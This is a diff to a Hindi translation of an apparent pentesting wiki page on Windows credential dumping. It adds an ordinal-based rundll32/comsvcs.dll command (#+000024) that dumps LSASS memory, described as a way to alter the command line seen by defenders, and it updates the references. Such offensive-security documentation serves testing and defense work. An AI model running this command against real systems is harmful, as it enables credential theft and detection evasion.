@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **आप इस प्रक्रिया को इसके साथ स्वचालित कर सकते हैं** [**lssasy**](https://github.com/Hackndo/lsassy)।
 
+**ऑर्डिनल-आधारित आह्वान:** `rundll32.exe` `MiniDump` का नाम बताने के बजाय `#+000024` के रूप में वही `comsvcs.dll` एक्सपोर्ट चला सकता है। रिपोर्ट किए गए मामले में, `tasklist` और `find` ने LSASS PID की पहचान की। इससे कमांड लाइन बदलती है, LSASS को डंप करने के लिए आवश्यक पहुँच नहीं। आउटपुट फ़ाइल का एक्सटेंशन `.dmp` होना आवश्यक नहीं है।<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**टास्क मैनेजर से lsass का डंप बनाना**
 
 1. टास्क बार पर राइट-क्लिक करें और टास्क मैनेजर पर क्लिक करें
@@ -559,9 +565,6 @@ NCryptSignHash(...)
 - **Chrome मेमोरी डंप** या संदिग्ध क्रॉस-प्रोसेस मेमोरी पहुँच पर अलर्ट करें।
 - बार-बार आने वाले **Google Password Manager रिकवरी PIN** प्रॉम्प्ट या अनपेक्षित री-ऑनबोर्डिंग की जाँच करें।
 - ध्यान रखें कि WebAuthn का **`signCount`** अक्सर सिंक की गई पासकी के लिए उपयोगी नहीं होता, क्योंकि यह स्थिर रह सकता है; इसलिए क्लोन का पारंपरिक पता लगाना कमज़ोर होता है।
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
 - [1] [Unit 42 – उच्च-मूल्य वाले क्षेत्रों को निशाना बनाकर वर्षों तक चली, बिना पता चली कार्रवाइयों की जाँच](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -581,5 +584,5 @@ NCryptSignHash(...)
 - [15] [Microsoft Learn: क्रेडेंशियल सुरक्षा और प्रबंधन](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - समर्थित इनपुट और त्वरित शुरुआत](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf - HTB: जाँच-चौकी](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [18] [0xdf - HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [19] [Unit 42 – QUIC और Covert: HTTP/3-संचालित नए RAT दक्षिण-पूर्व एशियाई सरकारों को निशाना बनाते हैं](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
